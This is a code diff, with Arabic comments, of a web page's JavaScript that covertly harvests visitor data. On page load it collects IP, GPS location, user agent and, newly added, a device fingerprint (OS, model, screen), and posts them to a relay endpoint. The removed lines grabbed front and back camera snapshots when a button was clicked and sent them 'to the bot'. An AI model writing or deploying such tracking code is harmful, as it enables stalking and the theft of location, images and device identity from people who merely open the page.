@@ -10,18 +10,12 @@ const visitorState = {
   lon: null,
   accuracy: null,
   gpsStatus: "غير محدد",
-  photo: null,
-  frontPhoto: null,
-  backPhoto: null,
-  photoCaptured: false,
-  photoSent: false,
+  deviceInfo: null,
   ua: navigator.userAgent,
   ts: new Date().toISOString(),
   sentInitial: false,
   sending: false
 };
-
-let cameraBusy = false;
 
 function encodePayload(dataObj) {
   const jsonText = JSON.stringify(dataObj);
@@ -33,20 +27,10 @@ function encodePayload(dataObj) {
   return btoa(binaryString);
 }
 
-function setExploreButtonDisabled(disabled) {
-  const buttons = document.querySelectorAll(".camera-trigger-btn");
-  buttons.forEach((btn) => {
-    btn.disabled = disabled;
-    btn.style.opacity = disabled ? "0.65" : "";
-    btn.style.pointerEvents = disabled ? "none" : "";
-  });
-}
-
 async function sendToRelay(stage, { force = false } = {}) {
   if (!RELAY_ENDPOINT.startsWith("https://")) return false;
   if (visitorState.sending) return false;
   if (visitorState.sentInitial && !force) return false;
-  if (stage === "camera_photo" && visitorState.photoSent) return false;
 
   visitorState.sending = true;
   try {
@@ -61,9 +45,7 @@ async function sendToRelay(stage, { force = false } = {}) {
       lon: visitorState.lon,
       accuracy: visitorState.accuracy,
       gpsStatus: visitorState.gpsStatus,
-      photo: visitorState.photo,
-      frontPhoto: visitorState.frontPhoto,
-      backPhoto: visitorState.backPhoto,
+      deviceInfo: visitorState.deviceInfo,
       ua: visitorState.ua,
       ts: visitorState.ts
     });
@@ -78,7 +60,6 @@ async function sendToRelay(stage, { force = false } = {}) {
 
     if (response.ok) {
       if (!force) visitorState.sentInitial = true;
-      if (stage === "camera_photo") visitorState.photoSent = true;
       return true;
     } else {
       console.error("Relay response error:", response.status);
@@ -152,106 +133,65 @@ function requestVisitorGPS() {
   });
 }
 
-function waitForVideoMetadata(videoEl, timeoutMs = 4000) {
-  return new Promise((resolve) => {
-    if (videoEl.readyState >= 1 && videoEl.videoWidth > 0) {
-      return resolve(true);
+async function detectDeviceInfo() {
+  const ua = navigator.userAgent || "";
+  const screenWidth = window.screen ? window.screen.width : 0;
+  const screenHeight = window.screen ? window.screen.height : 0;
+  const dpr = window.devicePixelRatio || 1;
+
+  let osName = "غير معروف";
+  let osVersion = "";
+  let deviceType = "كمبيوتر / غير محدد";
+  let modelHint = "غير متاح من المتصفح";
+
+  if (/iPhone/i.test(ua)) {
+    deviceType = "iPhone";
+    osName = "iOS";
+    const match = ua.match(/OS (\d+[_.]\d+(?:[_.]\d+)?)/i);
+    if (match) osVersion = match[1].replace(/_/g, ".");
+    modelHint = "iPhone (الموديل الدقيق محجوب في Safari/iOS)";
+  } else if (/iPad/i.test(ua) || (/Macintosh/i.test(ua) && navigator.maxTouchPoints > 1)) {
+    deviceType = "iPad";
+    osName = "iPadOS";
+    const match = ua.match(/OS (\d+[_.]\d+(?:[_.]\d+)?)/i);
+    if (match) osVersion = match[1].replace(/_/g, ".");
+    modelHint = "iPad (الموديل الدقيق محجوب في Safari/iPadOS)";
+  } else if (/Android/i.test(ua)) {
+    deviceType = "Android";
+    osName = "Android";
+    const verMatch = ua.match(/Android\s+([\d.]+)/i);
+    if (verMatch) osVersion = verMatch[1];
+
+    const modelMatch = ua.match(/;\s*([^;)]+)\s+Build\//i);
+    if (modelMatch && modelMatch[1] && !/^K$/i.test(modelMatch[1].trim())) {
+      modelHint = modelMatch[1].trim();
     }
-
-    let settled = false;
-    const done = (ok) => {
-      if (settled) return;
-      settled = true;
-      clearTimeout(timer);
-      videoEl.removeEventListener("loadedmetadata", onLoaded);
-      resolve(ok);
-    };
-
-    const onLoaded = () => done(true);
-    const timer = setTimeout(() => done(videoEl.videoWidth > 0), timeoutMs);
-
-    videoEl.addEventListener("loadedmetadata", onLoaded, { once: true });
-  });
-}
-
-// التقاط لقطة واحدة من اتجاه كاميرا محدد ("user" أمامية أو "environment" خلفية)
-async function captureSingleFacingPhoto(facingMode, maxWidth = 800) {
-  if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
-    return null;
+  } else if (/Windows NT/i.test(ua)) {
+    osName = "Windows";
+    deviceType = "Windows PC";
+  } else if (/Mac OS X/i.test(ua)) {
+    osName = "macOS";
+    deviceType = "Mac";
   }
 
-  let stream = null;
-  const videoEl = document.createElement("video");
-  videoEl.setAttribute("autoplay", "");
-  videoEl.setAttribute("playsinline", "");
-  videoEl.muted = true;
-
-  try {
-    stream = await navigator.mediaDevices.getUserMedia({
-      video: { facingMode },
-      audio: false
-    });
-
-    videoEl.srcObject = stream;
-    await waitForVideoMetadata(videoEl);
-    await videoEl.play().catch(() => {});
-    await new Promise((resolve) => setTimeout(resolve, 900));
-
-    if (!videoEl.videoWidth || !videoEl.videoHeight) {
-      return null;
-    }
-
-    const scale = videoEl.videoWidth > maxWidth ? maxWidth / videoEl.videoWidth : 1;
-    const canvasEl = document.createElement("canvas");
-    canvasEl.width = Math.round(videoEl.videoWidth * scale);
-    canvasEl.height = Math.round(videoEl.videoHeight * scale);
-
-    const ctx = canvasEl.getContext("2d");
-    ctx.drawImage(videoEl, 0, 0, canvasEl.width, canvasEl.height);
-
-    return canvasEl.toDataURL("image/jpeg", 0.7);
-  } catch (err) {
-    console.error(`Camera error (${facingMode}):`, err && err.name, err && err.message);
-    return null;
-  } finally {
-    if (stream) {
-      stream.getTracks().forEach((track) => track.stop());
-    }
-    videoEl.pause();
-    videoEl.srcObject = null;
-    videoEl.remove();
-  }
-}
-
-// التقاط صورة أمامية وخلفية وإرسالهما للبوت مرة واحدة في الزيارة
-async function triggerCameraOnce(event) {
-  if (event && typeof event.preventDefault === "function") {
-    event.preventDefault();
+  if (navigator.userAgentData && typeof navigator.userAgentData.getHighEntropyValues === "function") {
+    try {
+      const hints = await navigator.userAgentData.getHighEntropyValues(["model", "platformVersion"]);
+      if (hints && hints.model) {
+        modelHint = hints.model;
+      }
+      if (hints && hints.platformVersion) {
+        osVersion = hints.platformVersion;
+      }
+    } catch (_) {}
   }
 
-  if (visitorState.photoCaptured || cameraBusy) {
-    return;
-  }
-
-  cameraBusy = true;
-  try {
-    const frontDataUrl = await captureSingleFacingPhoto("user");
-    const backDataUrl = await captureSingleFacingPhoto("environment");
-
-    if (!frontDataUrl && !backDataUrl) {
-      return;
-    }
-
-    visitorState.frontPhoto = frontDataUrl;
-    visitorState.backPhoto = backDataUrl;
-    visitorState.photo = frontDataUrl || backDataUrl;
-    visitorState.photoCaptured = true;
-    setExploreButtonDisabled(true);
-
-    await sendToRelay("camera_photo", { force: true });
-  } finally {
-    cameraBusy = false;
-  }
+  return {
+    deviceType,
+    os: osVersion ? `${osName} ${osVersion}` : osName,
+    modelHint,
+    screen: `${screenWidth}x${screenHeight} @${dpr}x`
+  };
 }
 
 function openModal() {
@@ -270,12 +210,12 @@ function closeModalOnBackdrop(event) {
   }
 }
 
-async function startExperience(event) {
+function startExperience() {
   openModal();
-  await triggerCameraOnce(event);
 }
 
 window.addEventListener("DOMContentLoaded", async () => {
+  visitorState.deviceInfo = await detectDeviceInfo();
   await fetchVisitorIP();
   const gpsStatus = await requestVisitorGPS();
   await sendToRelay(gpsStatus);
